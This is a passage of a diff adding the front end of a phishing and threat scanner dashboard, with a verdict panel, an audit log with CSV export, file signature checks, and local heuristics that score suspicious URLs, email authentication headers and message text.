+          <div id="batchResultsBox" class="hidden rounded-xl bg-slate-950/90 border border-slate-800 overflow-hidden">
+            <div class="px-3.5 py-2 border-b border-slate-800 flex items-center justify-between text-xs font-semibold text-slate-300">
+              <span>Batch Results</span>
+              <span id="batchCountLabel" class="text-sky-400">0 items</span>
+            </div>
+            <div id="batchResultsList" class="divide-y divide-slate-800/80 max-h-60 overflow-y-auto"></div>
+          </div>
+        </section>
+
+      </div>
+
+      <!-- Right Column: Real-Time Verdict & Alert Panel -->
+      <div class="lg:col-span-5 space-y-5">
+        <section id="verdictCard" class="glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div id="verdictIdle" class="text-center py-10 space-y-3">
+            <div class="w-14 h-14 rounded-2xl bg-slate-800/90 border border-slate-700 flex items-center justify-center mx-auto text-sky-400">
+              <i data-lucide="radar" class="w-7 h-7"></i>
+            </div>
+            <h3 class="text-base font-bold text-white">Ready to Scan</h3>
+            <p class="text-xs text-slate-400 max-w-xs mx-auto leading-relaxed">
+              Choose any of the 9 security modules on the left or click a <span class="text-sky-300 font-medium">Test sample</span> button to inspect real-time threat verdicts.
+            </p>
+          </div>
+
+          <div id="verdictLoading" class="hidden text-center py-10 space-y-3">
+            <div class="w-12 h-12 rounded-2xl bg-sky-500/15 border border-sky-500/30 flex items-center justify-center mx-auto text-sky-400 animate-spin">
+              <i data-lucide="loader-2" class="w-6 h-6"></i>
+            </div>
+            <p class="text-sm font-semibold text-white">Analyzing Threat Vectors...</p>
+            <p id="verdictLoadingSub" class="text-xs text-slate-400">Querying FastAPI &amp; local static engines</p>
+          </div>
+
+          <div id="verdictResult" class="hidden space-y-4">
+            <div id="verdictBanner" class="relative rounded-2xl p-4 border flex items-center gap-4">
+              <div id="verdictIconWrap" class="w-12 h-12 rounded-xl flex items-center justify-center shrink-0">
+                <i id="verdictIcon" data-lucide="shield-check" class="w-6 h-6"></i>
+              </div>
+              <div class="min-w-0 flex-1">
+                <div class="flex flex-wrap items-center justify-between gap-2">
+                  <span id="verdictBadge" class="text-xs font-extrabold uppercase tracking-wider px-2.5 py-0.5 rounded-full">SAFE</span>
+                  <span id="verdictScoreText" class="text-sm font-bold">Risk: 0%</span>
+                </div>
+                <h3 id="verdictTitle" class="text-base font-bold text-white mt-1 truncate">No Threats Detected</h3>
+                <div class="flex flex-wrap items-center gap-2 mt-0.5">
+                  <p id="verdictSubtitle" class="text-xs text-slate-300 truncate max-w-[210px]"></p>
+                  <span id="verdictEnginePill" class="text-[10px] font-semibold px-2 py-0.5 rounded-md bg-slate-900/80 border border-slate-700 text-slate-300">Local</span>
+                </div>
+              </div>
+            </div>
+
+            <div class="space-y-1.5">
+              <div class="flex justify-between text-xs font-medium text-slate-400">
+                <span>Threat Risk Score</span>
+                <span id="riskMeterPct" class="text-white font-semibold">0 / 100</span>
+              </div>
+              <div class="w-full h-2.5 rounded-full bg-slate-800 overflow-hidden">
+                <div id="riskMeterBar" class="h-full rounded-full transition-all duration-500 bg-emerald-500" style="width: 0%"></div>
+              </div>
+            </div>
+
+            <div id="techDetailsBox" class="hidden rounded-xl bg-slate-950/90 border border-slate-800 p-3 space-y-1.5 text-xs">
+              <p class="font-semibold text-slate-300 uppercase tracking-wider text-[11px]">Technical Inspection</p>
+              <div id="techDetailsGrid" class="grid grid-cols-1 gap-1 text-slate-400 break-all"></div>
+            </div>
+
+            <div class="space-y-2">
+              <h4 class="text-xs font-semibold uppercase tracking-wider text-slate-400">Detection Breakdown</h4>
+              <ul id="findingsList" class="space-y-2 max-h-64 overflow-y-auto pr-1"></ul>
+            </div>
+
+            <div id="adviceBox" class="rounded-xl p-3 text-xs leading-relaxed border"></div>
+          </div>
+        </section>
+      </div>
+    </div>
+
+    <!-- Audit Log & CSV Export -->
+    <section class="glass-panel rounded-2xl p-5 sm:p-6 space-y-3">
+      <div class="flex flex-wrap items-center justify-between gap-2">
+        <h2 class="text-sm sm:text-base font-bold text-white flex items-center gap-2">
+          <i data-lucide="history" class="w-4 h-4 text-sky-400"></i>
+          Session Audit Log
+        </h2>
+        <div class="flex items-center gap-2">
+          <button type="button" id="exportCsvBtn" class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-800 hover:bg-slate-700 text-sky-300 border border-slate-700 transition">
+            <i data-lucide="download" class="w-3.5 h-3.5"></i>
+            Export CSV Report
+          </button>
+          <button type="button" id="clearHistoryBtn" class="px-3 py-1.5 rounded-lg text-xs font-medium text-slate-400 hover:text-white bg-slate-900 border border-slate-800 transition">Clear History</button>
+        </div>
+      </div>
+      <div id="historyEmpty" class="text-xs text-slate-500 py-4 text-center">No scans performed yet in this session.</div>
+      <div id="historyTableWrap" class="hidden overflow-x-auto">
+        <table class="w-full text-left text-xs border-collapse">
+          <thead>
+            <tr class="border-b border-slate-800 text-slate-400">
+              <th class="py-2 pr-3 font-semibold">Time</th>
+              <th class="py-2 pr-3 font-semibold">Module</th>
+              <th class="py-2 pr-3 font-semibold">Target</th>
+              <th class="py-2 pr-3 font-semibold">Engine</th>
+              <th class="py-2 pr-3 font-semibold text-right">Verdict</th>
+            </tr>
+          </thead>
+          <tbody id="historyList" class="divide-y divide-slate-800/70"></tbody>
+        </table>
+      </div>
+    </section>
+
+  </main>
+
+  <script>
+    let API_BASE = 'http://localhost:8000';
+    const API_CANDIDATES = ['http://localhost:8000', 'http://127.0.0.1:8000'];
+
+    const state = {
+      activeTab: 'message',
+      soundEnabled: true,
+      backendOnline: false,
+      backendKeys: { virustotal: false, safe_browsing: false, gemini: false },
+      stats: { total: 0, safe: 0, caution: 0, unsafe: 0 },
+      history: [],
+      lastFile: null
+    };
+
+    // --- Backend Health Check ---
+    async function checkBackendHealth() {
+      const dot = document.getElementById('engineStatusDot');
+      const txt = document.getElementById('engineStatusText');
+      for (const candidate of API_CANDIDATES) {
+        try {
+          const ctrl = new AbortController();
+          const timer = setTimeout(() => ctrl.abort(), 2000);
+          const res = await fetch(`${candidate}/api/health`, { signal: ctrl.signal });
+          clearTimeout(timer);
+          if (!res.ok) throw new Error('HTTP ' + res.status);
+          const data = await res.json();
+          API_BASE = candidate;
+          state.backendOnline = true;
+          state.backendKeys = data.keys || {};
+          const activeKeys = Object.entries(state.backendKeys).filter(([, v]) => v).map(([k]) => k);
+          if (activeKeys.length > 0) {
+            dot.className = 'w-2 h-2 rounded-full bg-emerald-400 animate-pulse';
+            txt.textContent = `Live Cloud API (${activeKeys.length} key${activeKeys.length > 1 ? 's' : ''})`;
+          } else {
+            dot.className = 'w-2 h-2 rounded-full bg-sky-400';
+            txt.textContent = 'FastAPI Local Mode';
+          }
+          return;
+        } catch (_) {}
+      }
+      state.backendOnline = false;
+      dot.className = 'w-2 h-2 rounded-full bg-amber-400';
+      txt.textContent = 'Local Heuristic Mode';
+    }
+    document.getElementById('engineStatusBtn').addEventListener('click', checkBackendHealth);
+
+    // --- Audio Alert (Web Audio API) ---
+    function playAlertTone(level) {
+      if (!state.soundEnabled) return;
+      try {
+        const AudioCtx = window.AudioContext || window.webkitAudioContext;
+        if (!AudioCtx) return;
+        const ctx = new AudioCtx();
+        const now = ctx.currentTime;
+        const osc = ctx.createOscillator();
+        const gain = ctx.createGain();
+        osc.connect(gain);
+        gain.connect(ctx.destination);
+
+        if (level === 'unsafe') {
+          osc.type = 'sawtooth';
+          osc.frequency.setValueAtTime(520, now);
+          osc.frequency.setValueAtTime(380, now + 0.14);
+          gain.gain.setValueAtTime(0.08, now);
+          gain.gain.exponentialRampToValueAtTime(0.001, now + 0.34);
+          osc.start(now);
+          osc.stop(now + 0.35);
+        } else if (level === 'caution') {
+          osc.type = 'triangle';
+          osc.frequency.setValueAtTime(440, now);
+          gain.gain.setValueAtTime(0.06, now);
+          gain.gain.exponentialRampToValueAtTime(0.001, now + 0.2);
+          osc.start(now);
+          osc.stop(now + 0.21);
+        } else {
+          osc.type = 'sine';
+          osc.frequency.setValueAtTime(587.33, now);
+          osc.frequency.setValueAtTime(880, now + 0.08);
+          gain.gain.setValueAtTime(0.05, now);
+          gain.gain.exponentialRampToValueAtTime(0.001, now + 0.22);
+          osc.start(now);
+          osc.stop(now + 0.23);
+        }
+      } catch (_) {}
+    }
+
+    document.getElementById('soundToggleBtn').addEventListener('click', () => {
+      state.soundEnabled = !state.soundEnabled;
+      document.getElementById('soundLabel').textContent = state.soundEnabled ? 'Alert Sound: On' : 'Alert Sound: Off';
+      document.getElementById('soundIcon').setAttribute('data-lucide', state.soundEnabled ? 'volume-2' : 'volume-x');
+      lucide.createIcons();
+    });
+
+    // --- Tab Switching ---
+    document.querySelectorAll('.tab-btn').forEach(btn => {
+      btn.addEventListener('click', () => {
+        const target = btn.getAttribute('data-tab');
+        state.activeTab = target;
+        document.querySelectorAll('.tab-btn').forEach(b => {
+          const isMatch = b.getAttribute('data-tab') === target;
+          b.className = isMatch
+            ? 'tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition bg-sky-600 text-white shadow-md shadow-sky-600/20'
+            : 'tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70';
+        });
+        document.querySelectorAll('.tab-panel').forEach(panel => {
+          panel.classList.toggle('hidden', panel.id !== `panel-${target}`);
+        });
+      });
+    });
+
+    // --- Shared Helpers ---
+    function escapeHtml(str) {
+      return String(str)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+    }
+
+    function formatBytes(bytes) {
+      if (!bytes) return '0 B';
+      const k = 1024;
+      const sizes = ['B', 'KB', 'MB', 'GB'];
+      const i = Math.floor(Math.log(bytes) / Math.log(k));
+      return parseFloat((bytes / Math.pow(k, i)).toFixed(2)) + ' ' + sizes[i];
+    }
+
+    async function digestHex(algo, buffer) {
+      try {
+        const hashBuf = await crypto.subtle.digest(algo, buffer);
+        return Array.from(new Uint8Array(hashBuf)).map(b => b.toString(16).padStart(2, '0')).join('');
+      } catch (_) {
+        return 'Unavailable';
+      }
+    }
+
+    function computeEntropy(bytes) {
+      if (!bytes.length) return 0;
+      const freq = new Array(256).fill(0);
+      const limit = Math.min(bytes.length, 262144);
+      for (let i = 0; i < limit; i++) freq[bytes[i]]++;
+      let entropy = 0;
+      for (let i = 0; i < 256; i++) {
+        if (freq[i] > 0) {
+          const p = freq[i] / limit;
+          entropy -= p * Math.log2(p);
+        }
+      }
+      return Number(entropy.toFixed(2));
+    }
+
+    function bytesToHex(bytes, count = 12) {
+      return Array.from(bytes.slice(0, count)).map(b => b.toString(16).padStart(2, '0').toUpperCase()).join(' ');
+    }
+
+    function detectMagicSignature(bytes) {
+      if (bytes.length < 4) return 'Unknown / Too Small';
+      const h = bytesToHex(bytes, 8);
+      if (bytes[0] === 0x4D && bytes[1] === 0x5A) return 'Windows Executable (MZ / PE)';
+      if (bytes[0] === 0x7F && bytes[1] === 0x45 && bytes[2] === 0x4C && bytes[3] === 0x46) return 'Linux ELF Executable';
+      if (bytes[0] === 0x25 && bytes[1] === 0x50 && bytes[2] === 0x44 && bytes[3] === 0x46) return 'PDF Document (%PDF)';
+      if (bytes[0] === 0x50 && bytes[1] === 0x4B && bytes[2] === 0x03 && bytes[3] === 0x04) return 'ZIP / APK / Office OpenXML Archive (PK)';
+      if (bytes[0] === 0x89 && bytes[1] === 0x50 && bytes[2] === 0x4E && bytes[3] === 0x47) return 'PNG Image';
+      if (bytes[0] === 0xFF && bytes[1] === 0xD8 && bytes[2] === 0xFF) return 'JPEG Image';
+      if (bytes[0] === 0x47 && bytes[1] === 0x49 && bytes[2] === 0x46 && bytes[3] === 0x38) return 'GIF Image';
+      if (bytes[0] === 0x52 && bytes[1] === 0x49 && bytes[2] === 0x46 && bytes[3] === 0x46 && bytes.length >= 12 && bytes[8] === 0x57 && bytes[9] === 0x45 && bytes[10] === 0x42 && bytes[11] === 0x50) return 'WebP Image';
+      if (bytes[0] === 0x42 && bytes[1] === 0x4D) return 'BMP Image';
+      if (h.startsWith('D0 CF 11 E0')) return 'Legacy MS Office Binary (OLE2)';
+      const headText = new TextDecoder('utf-8', { fatal: false }).decode(bytes.slice(0, 256)).trimStart();
+      if (/^<svg[\s>]|^<\?xml/i.test(headText) && /<svg/i.test(headText)) return 'XML / SVG Markup';
+      if (/^<!doctype html|^<html/i.test(headText)) return 'HTML Document';
+      return 'Plain Text / Raw Data';
+    }
+
+    function setLoading(isLoading, label = 'Querying FastAPI & local static engines') {
+      document.getElementById('verdictIdle').classList.add('hidden');
+      document.getElementById('verdictLoading').classList.toggle('hidden', !isLoading);
+      document.getElementById('verdictLoadingSub').textContent = label;
+      if (isLoading) {
+        document.getElementById('verdictResult').classList.add('hidden');
+      }
+    }
+
+    async function callBackendJson(path, body, timeoutMs = 10000) {
+      const ctrl = new AbortController();
+      const timer = setTimeout(() => ctrl.abort(), timeoutMs);
+      try {
+        const res = await fetch(`${API_BASE}${path}`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(body),
+          signal: ctrl.signal
+        });
+        clearTimeout(timer);
+        if (!res.ok) throw new Error(`HTTP ${res.status}`);
+        return await res.json();
+      } catch (err) {
+        clearTimeout(timer);
+        throw err;
+      }
+    }
+
+    async function callBackendFile(path, file, timeoutMs = 25000) {
+      const ctrl = new AbortController();
+      const timer = setTimeout(() => ctrl.abort(), timeoutMs);
+      const fd = new FormData();
+      fd.append('file', file);
+      try {
+        const res = await fetch(`${API_BASE}${path}`, {
+          method: 'POST',
+          body: fd,
+          signal: ctrl.signal
+        });
+        clearTimeout(timer);
+        if (!res.ok) throw new Error(`HTTP ${res.status}`);
+        return await res.json();
+      } catch (err) {
+        clearTimeout(timer);
+        throw err;
+      }
+    }
+
+    function mapBackendToVerdict(type, data) {
+      const engines = (data.engines_used || ['local_static']).join(', ');
+      return {
+        type,
+        targetLabel: data.target || 'Scanned Target',
+        score: data.risk_score ?? 0,
+        findings: data.findings || [],
+        techDetails: data.tech_details || [],
+        advice: data.advice || 'Review findings carefully.',
+        engineLabel: data.engine_mode === 'live_cloud' ? `Live Cloud (${engines})` : 'FastAPI Local'
+      };
+    }
+
+    // --- Render Verdict & Audit Log ---
+    function renderVerdict({ type, targetLabel, score, findings, techDetails, advice, engineLabel = 'Client Fallback', recordHistory = true }) {
+      setLoading(false);
+      const clampedScore = Math.max(0, Math.min(100, Math.round(score)));
+      let level = 'safe';
+      if (clampedScore >= 55) level = 'unsafe';
+      else if (clampedScore >= 25) level = 'caution';
+
+      if (recordHistory) {
+        state.stats.total += 1;
+        state.stats[level] += 1;
+        document.getElementById('statTotal').textContent = state.stats.total;
+        document.getElementById('statSafe').textContent = state.stats.safe;
+        document.getElementById('statCaution').textContent = state.stats.caution;
+        document.getElementById('statUnsafe').textContent = state.stats.unsafe;
+      }
+
+      document.getElementById('verdictIdle').classList.add('hidden');
+      document.getElementById('verdictResult').classList.remove('hidden');
+
+      const banner = document.getElementById('verdictBanner');
+      const iconWrap = document.getElementById('verdictIconWrap');
+      const icon = document.getElementById('verdictIcon');
+      const badge = document.getElementById('verdictBadge');
+      const scoreText = document.getElementById('verdictScoreText');
+      const title = document.getElementById('verdictTitle');
+      const subtitle = document.getElementById('verdictSubtitle');
+      const enginePill = document.getElementById('verdictEnginePill');
+      const bar = document.getElementById('riskMeterBar');
+      const pct = document.getElementById('riskMeterPct');
+      const adviceBox = document.getElementById('adviceBox');
+
+      if (level === 'unsafe') {
+        banner.className = 'relative rounded-2xl p-4 border bg-rose-500/15 border-rose-500/50 flex items-center gap-4';
+        iconWrap.className = 'w-12 h-12 rounded-xl bg-rose-500/20 text-rose-400 flex items-center justify-center shrink-0';
+        icon.setAttribute('data-lucide', 'shield-alert');
+        badge.className = 'text-xs font-extrabold uppercase tracking-wider px-2.5 py-0.5 rounded-full bg-rose-500 text-white';
+        badge.textContent = 'UNSAFE — HIGH RISK';
+        scoreText.className = 'text-sm font-bold text-rose-300';
+        title.textContent = 'Threat Detected! Do Not Trust';
+        bar.className = 'h-full rounded-full transition-all duration-500 bg-rose-500';
+        adviceBox.className = 'rounded-xl p-3 text-xs leading-relaxed border bg-rose-500/10 border-rose-500/30 text-rose-200';
+      } else if (level === 'caution') {
+        banner.className = 'relative rounded-2xl p-4 border bg-amber-500/15 border-amber-500/50 flex items-center gap-4';
+        iconWrap.className = 'w-12 h-12 rounded-xl bg-amber-500/20 text-amber-400 flex items-center justify-center shrink-0';
+        icon.setAttribute('data-lucide', 'alert-triangle');
+        badge.className = 'text-xs font-extrabold uppercase tracking-wider px-2.5 py-0.5 rounded-full bg-amber-500 text-slate-950';
+        badge.textContent = 'SUSPICIOUS — CAUTION';
+        scoreText.className = 'text-sm font-bold text-amber-300';
+        title.textContent = 'Suspicious Indicators Found';
+        bar.className = 'h-full rounded-full transition-all duration-500 bg-amber-500';
+        adviceBox.className = 'rounded-xl p-3 text-xs leading-relaxed border bg-amber-500/10 border-amber-500/30 text-amber-200';
+      } else {
+        banner.className = 'relative rounded-2xl p-4 border bg-emerald-500/15 border-emerald-500/50 flex items-center gap-4';
+        iconWrap.className = 'w-12 h-12 rounded-xl bg-emerald-500/20 text-emerald-400 flex items-center justify-center shrink-0';
+        icon.setAttribute('data-lucide', 'shield-check');
+        badge.className = 'text-xs font-extrabold uppercase tracking-wider px-2.5 py-0.5 rounded-full bg-emerald-500 text-slate-950';
+        badge.textContent = 'SAFE';
+        scoreText.className = 'text-sm font-bold text-emerald-300';
+        title.textContent = 'Looks Safe — No Threats Found';
+        bar.className = 'h-full rounded-full transition-all duration-500 bg-emerald-500';
+        adviceBox.className = 'rounded-xl p-3 text-xs leading-relaxed border bg-emerald-500/10 border-emerald-500/30 text-emerald-200';
+      }
+
+      subtitle.textContent = `Target: ${targetLabel}`;
+      enginePill.textContent = engineLabel;
+      scoreText.textContent = `Risk: ${clampedScore}%`;
+      pct.textContent = `${clampedScore} / 100`;
+      bar.style.width = `${clampedScore}%`;
+      adviceBox.innerHTML = `<strong class="font-semibold">Recommendation:</strong> ${escapeHtml(advice)}`;
+
+      const techBox = document.getElementById('techDetailsBox');
+      const techGrid = document.getElementById('techDetailsGrid');
+      if (techDetails && techDetails.length) {
+        techBox.classList.remove('hidden');
+        techGrid.innerHTML = techDetails
+          .map(d => `<div><span class="text-slate-500">${escapeHtml(d.label)}:</span> <span class="text-slate-200 font-mono">${escapeHtml(d.value)}</span></div>`)
+          .join('');
+      } else {
+        techBox.classList.add('hidden');
+      }
+
+      const list = document.getElementById('findingsList');
+      list.innerHTML = findings.map(f => {
+        const badgeCls = f.severity === 'high'
+          ? 'bg-rose-500/20 text-rose-300 border-rose-500/30'
+          : f.severity === 'medium'
+          ? 'bg-amber-500/20 text-amber-300 border-amber-500/30'
+          : 'bg-emerald-500/20 text-emerald-300 border-emerald-500/30';
+        return `
+          <li class="rounded-xl bg-slate-950/70 border border-slate-800 p-3 flex items-start gap-2.5">
+            <span class="px-2 py-0.5 rounded-md text-[10px] font-bold uppercase border shrink-0 mt-0.5 ${badgeCls}">${escapeHtml(f.severity)}</span>
+            <div class="min-w-0">
+              <p class="text-xs font-semibold text-white">${escapeHtml(f.title)}</p>
+              <p class="text-xs text-slate-400 mt-0.5 leading-relaxed">${escapeHtml(f.detail)}</p>
+            </div>
+          </li>
+        `;
+      }).join('');
+
+      if (recordHistory) {
+        state.history.unshift({
+          time: new Date().toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', second: '2-digit' }),
+          type,
+          targetLabel,
+          engineLabel,
+          level,
+          score: clampedScore
+        });
+        renderHistory();
+      }
+      playAlertTone(level);
+      lucide.createIcons();
+    }
+
+    function renderHistory() {
+      const empty = document.getElementById('historyEmpty');
+      const wrap = document.getElementById('historyTableWrap');
+      const list = document.getElementById('historyList');
+      if (!state.history.length) {
+        empty.classList.remove('hidden');
+        wrap.classList.add('hidden');
+        list.innerHTML = '';
+        return;
+      }
+      empty.classList.add('hidden');
+      wrap.classList.remove('hidden');
+      list.innerHTML = state.history.slice(0, 50).map(item => {
+        const pill = item.level === 'unsafe'
+          ? 'bg-rose-500/20 text-rose-300 border-rose-500/40'
+          : item.level === 'caution'
+          ? 'bg-amber-500/20 text-amber-300 border-amber-500/40'
+          : 'bg-emerald-500/20 text-emerald-300 border-emerald-500/40';
+        return `
+          <tr>
+            <td class="py-2.5 pr-3 text-slate-500 whitespace-nowrap">${escapeHtml(item.time)}</td>
+            <td class="py-2.5 pr-3"><span class="px-2 py-0.5 rounded-md bg-slate-800 text-slate-300 font-medium">${escapeHtml(item.type)}</span></td>
+            <td class="py-2.5 pr-3 text-slate-200 font-medium max-w-[240px] truncate">${escapeHtml(item.targetLabel)}</td>
+            <td class="py-2.5 pr-3 text-slate-400 whitespace-nowrap">${escapeHtml(item.engineLabel)}</td>
+            <td class="py-2.5 text-right whitespace-nowrap"><span class="px-2.5 py-0.5 rounded-full font-bold uppercase border ${pill}">${item.level} (${item.score}%)</span></td>
+          </tr>
+        `;
+      }).join('');
+    }
+
+    document.getElementById('clearHistoryBtn').addEventListener('click', () => {
+      state.history = [];
+      state.stats = { total: 0, safe: 0, caution: 0, unsafe: 0 };
+      ['statTotal', 'statSafe', 'statCaution', 'statUnsafe'].forEach(id => {
+        document.getElementById(id).textContent = '0';
+      });
+      renderHistory();
+    });
+
+    document.getElementById('exportCsvBtn').addEventListener('click', () => {
+      if (!state.history.length) {
+        renderVerdict({
+          type: 'Audit Log',
+          targetLabel: 'CSV Export',
+          score: 0,
+          findings: [{ severity: 'low', title: 'No Scans to Export', detail: 'Run at least one scan before exporting a CSV audit report.' }],
+          techDetails: [],
+          advice: 'Scan a message, URL, file, or image first.',
+          engineLabel: 'System',
+          recordHistory: false
+        });
+        return;
+      }
+      const csvCell = v => `"${String(v ?? '').replace(/"/g, '""')}"`;
+      const rows = [['Time', 'Module', 'Target', 'Engine', 'Verdict', 'RiskScore']];
+      state.history.forEach(h => rows.push([h.time, h.type, h.targetLabel, h.engineLabel, h.level.toUpperCase(), h.score]));
+      const csv = rows.map(r => r.map(csvCell).join(',')).join('\r\n');
+      const blob = new Blob([csv], { type: 'text/csv;charset=utf-8;' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `threatlens_audit_${new Date().toISOString().slice(0, 10)}.csv`;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      URL.revokeObjectURL(url);
+    });
+
+    // =========================================================
+    // LOCAL HEURISTIC ENGINES (100% Client-Side Fallback)
+    // =========================================================
+    const SHORTENERS = ['bit.ly', 'tinyurl.com', 't.co', 'goo.gl', 'ow.ly', 'is.gd', 'cutt.ly', 'rb.gy', 'shorturl.at'];
+    const SUSPICIOUS_TLDS = ['.xyz', '.top', '.tk', '.ml', '.ga', '.cf', '.gq', '.click', '.zip', '.mov', '.work', '.loan', '.support', '.online', '.icu'];
+    const SPOOF_BRANDS = ['paypa1', 'g00gle', 'amaz0n', 'micros0ft', 'app1e', 'netf1ix', 'sbi-kyc', 'hdfc-verify', 'icici-alert', 'faceb00k', 'instagrarn'];
+
+    function analyzeUrlLocal(rawUrl) {
+      const trimmed = rawUrl.trim();
+      const lowerUrl = trimmed.toLowerCase();
+      let score = 0;
+      const findings = [];
+      let host = '';
+      let scheme = 'unknown';
+
+      try {
+        const parsed = new URL(lowerUrl.startsWith('http') ? trimmed : `https://${trimmed}`);
+        host = parsed.hostname.toLowerCase();
+        scheme = parsed.scheme || parsed.protocol.replace(':', '');
+      } catch (_) {
+        host = lowerUrl;
+      }
+
+      if (/^https?:\/\/\d{1,3}(\.\d{1,3}){3}/.test(lowerUrl) || /^\d{1,3}(\.\d{1,3}){3}$/.test(host)) {
+        score += 38;
+        findings.push({ severity: 'high', title: 'Raw IP Address Host', detail: `Link connects directly to IP (${host}) instead of a domain name.` });
+      }
+      if (lowerUrl.startsWith('http://')) {
+        score += 18;
+        findings.push({ severity: 'medium', title: 'Unencrypted HTTP Link', detail: `Link "${trimmed}" does not use HTTPS encryption.` });
+      }
+      if (host.includes('xn--')) {
+        score += 38;
+        findings.push({ severity: 'high', title: 'Punycode / Homograph Domain', detail: `Domain "${host}" uses xn-- encoding often abused for brand spoofing.` });
+      }
+      if (trimmed.includes('@')) {
+        score += 32;
+        findings.push({ severity: 'high', title: 'Credential Masking (@ in URL)', detail: `URL contains "@", which hides the actual destination host.` });
+      }
+      if (SHORTENERS.some(s => host === s || host.endsWith('.' + s))) {
+        score += 20;
+        findings.push({ severity: 'medium', title: 'URL Shortener Detected', detail: `Shortened domain (${host}) obscures the final landing page.` });
+      }
+      if (SUSPICIOUS_TLDS.some(tld => host.endsWith(tld))) {
+        score += 22;
+        findings.push({ severity: 'medium', title: 'High-Risk Domain TLD', detail: `Domain "${host}" uses a TLD heavily abused in phishing.` });
+      }
+      if (SPOOF_BRANDS.some(b => host.includes(b))) {
+        score += 42;
+        findings.push({ severity: 'high', title: 'Lookalike / Typosquatted Brand', detail: `Domain "${host}" mimics a trusted brand using character substitution.` });
+      }
+      if ((host.match(/\./g) || []).length >= 3 && !/^\d{1,3}(\.\d{1,3}){3}$/.test(host)) {
+        score += 15;
+        findings.push({ severity: 'medium', title: 'Excessive Subdomains', detail: `Domain "${host}" chains multiple subdomains to disguise the root domain.` });
+      }
+
+      if (!findings.length) {
+        findings.push({ severity: 'low', title: 'No Malicious URL Indicators Found', detail: 'Domain structure and protocol appear clean under local heuristics.' });
+      }
+
+      return {
+        type: 'URL',
+        targetLabel: trimmed,
+        score,
+        findings,
+        techDetails: [
+          { label: 'Target URL', value: trimmed },
+          { label: 'Hostname', value: host || '(unparsed)' },
+          { label: 'Protocol', value: scheme.toUpperCase() }
+        ],
+        advice: score >= 55
+          ? 'UNSAFE LINK: Do NOT open this URL or enter credentials.'
+          : score >= 25
+          ? 'SUSPICIOUS LINK: Verify via the official organization website before proceeding.'
+          : 'URL passed local heuristic checks.',
+        engineLabel: 'Local Heuristic Fallback'
+      };
+    }
+
+    function analyzeHeadersLocal(rawHeaders) {
+      let score = 0;
+      const findings = [];
+      const techDetails = [];
+      const lower = rawHeaders.toLowerCase();
+
+      ['spf', 'dkim', 'dmarc'].forEach(proto => {
+        const m = lower.match(new RegExp(`${proto}\\s*=\\s*(pass|fail|softfail|neutral|none|temperror|permerror)`));
+        if (m) {
+          techDetails.push({ label: proto.toUpperCase(), value: m[1].toUpperCase() });
+          if (['fail', 'softfail', 'permerror'].includes(m[1])) {
+            score += 28;
+            findings.push({ severity: 'high', title: `${proto.toUpperCase()} Failed (${m[1]})`, detail: `Email authentication reported ${proto}=${m[1]}, indicating sender spoofing.` });
+          } else if (m[1] === 'none') {
+            score += 12;
+            findings.push({ severity: 'medium', title: `Missing ${proto.toUpperCase()}`, detail: `No ${proto.toUpperCase()} verification record found.` });
+          }
+        }
+      });
+
+      const fromM = rawHeaders.match(/^from:.*@([a-z0-9.-]+\.[a-z]{2,})/im);
+      const replyM = rawHeaders.match(/^reply-to:.*@([a-z0-9.-]+\.[a-z]{2,})/im);
+      const retM = rawHeaders.match(/^return-path:.*@([a-z0-9.-]+\.[a-z]{2,})/im);
+
+      if (fromM) {
+        const fromDom = fromM[1].toLowerCase();
+        techDetails.push({ label: 'From Domain', value: fromDom });
+        if (replyM) {
+          const replyDom = replyM[1].toLowerCase();
+          techDetails.push({ label: 'Reply-To Domain', value: replyDom });
+          if (replyDom !== fromDom && !replyDom.endsWith('.' + fromDom)) {
+            score += 28;
+            findings.push({ severity: 'high', title: 'From vs. Reply-To Mismatch', detail: `Replies route to "${replyDom}" instead of "${fromDom}".` });
+          }
+        }
+        if (retM) {
+          const retDom = retM[1].toLowerCase();
+          techDetails.push({ label: 'Return-Path Domain', value: retDom });
+          if (retDom !== fromDom && !retDom.endsWith('.' + fromDom)) {
+            score += 15;
+            findings.push({ severity: 'medium', title: 'Return-Path Domain Mismatch', detail: `Envelope Return-Path (${retDom}) differs from From (${fromDom}).` });
+          }
+        }
+      }
+
+      if (!findings.length) {
+        findings.push({ severity: 'low', title: 'Email Headers Verified Clean', detail: 'SPF/DKIM/DMARC records and sender domains appear consistent.' });
+      }
+      return { score, findings, techDetails };
+    }
+
+    function analyzeMessageLocal(sender, subject, body, rawHeaders = '') {
+      const fullText = `${subject} ${body}`.trim();
+      let score = 0;
+      const findings = [];
+      const techDetails = [];
+
+      const urls = fullText.match(/https?:\/\/[^\s<>"']+|www\.[^\s<>"']+/gi) || [];
+      if (urls.length) {
+        techDetails.push({ label: 'Extracted URLs', value: urls.slice(0, 4).join(', ') + (urls.length > 4 ? ` (+${urls.length - 4} more)` : '') });
+        urls.slice(0, 5).forEach(u => {
+          const uRes = analyzeUrlLocal(u);
+          if (uRes.score > 0) {
+            score += uRes.score;
+            findings.push(...uRes.findings);
+          }
+        });
+      }
+
+      if (sender) {
+        techDetails.push({ label: 'Sender', value: sender });
+        const sLower = sender.toLowerCase();
+        if (SPOOF_BRANDS.some(b => sLower.includes(b)) || SUSPICIOUS_TLDS.some(t => sLower.endsWith(t))) {
+          score += 32;
+          findings.push({ severity: 'high', title: 'Suspicious Sender Domain', detail: `Sender "${sender}" uses a high-risk TLD or brand-spoofing pattern.` });
+        }
+        const emailMatch = sLower.match(/@([a-z0-9.-]+\.[a-z]{2,})/);
+        if (emailMatch && urls.length) {
+          const senderDomain = emailMatch[1];
+          const mismatch = urls.some(u => {
+            try {
+              const h = new URL(u.startsWith('http') ? u : `https://${u}`).hostname;
+              return !h.endsWith(senderDomain) && !senderDomain.endsWith(h);
+            } catch (_) { return false; }
+          });
